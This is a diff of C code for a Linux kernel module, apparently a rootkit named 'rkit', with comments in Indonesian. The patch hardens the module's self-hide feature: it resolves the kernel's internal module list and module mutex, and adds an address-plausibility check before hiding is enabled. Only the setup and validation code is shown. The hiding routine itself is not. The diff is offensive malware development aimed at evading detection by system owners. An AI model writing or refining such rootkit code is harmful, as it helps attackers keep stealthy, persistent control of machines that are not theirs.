@@ -30,18 +30,33 @@ static struct list_head *g_modules;      /* &modules (list head) */
 static struct mutex *g_module_mutex;     /* kunci yang sama dgn kernel */
 static bool g_hidden;
 
+/*
+ * Heuristik: alamat wajar untuk kimage x86_64 (di luar rentang ini
+ * TIDAK boleh dipakai — mis. alamat stack/module = pasti salah).
+ * CATATAN jujur: alamat sampah dari bug resolver v1 (ffffffff8b200000,
+ * lihat resolver.c) MASIH berada di dalam range ini, jadi guard ini
+ * hanya lapis KEDUA; pertahanan utama = resolver v2 (kallsyms_lookup_name).
+ */
+static bool rk_plausible_kaddr(unsigned long a)
+{
+	return a >= 0xffffffff80000000UL && a < 0xffffffffc0000000UL;
+}
+
 int rk_modhide_init(void)
 {
-	g_modules = (struct list_head *)rk_lookup("modules");
-	g_module_mutex = (struct mutex *)rk_lookup("module_mutex");
+	unsigned long mod_list = rk_lookup("modules");
+	unsigned long mod_mtx = rk_lookup("module_mutex");
 
-	if (!g_modules || !g_module_mutex) {
-		pr_warn("rkit: symbol modules/module_mutex tak ditemukan"
-			" (KALLSYMS_ALL mati?) — fitur self-hide nonaktif\n");
+	if (!rk_plausible_kaddr(mod_list) || !rk_plausible_kaddr(mod_mtx)) {
+		pr_warn("rkit: symbol modules/module_mutex tidak valid"
+			" (tak ditemukan / di luar range kimage) —"
+			" fitur self-hide nonaktif\n");
 		g_modules = NULL;
 		g_module_mutex = NULL;
 		return -ENOENT;
 	}
+	g_modules = (struct list_head *)mod_list;
+	g_module_mutex = (struct mutex *)mod_mtx;
 	pr_info("rkit: self-hide siap (modules + module_mutex ditemukan)\n");
 	return 0;
 }
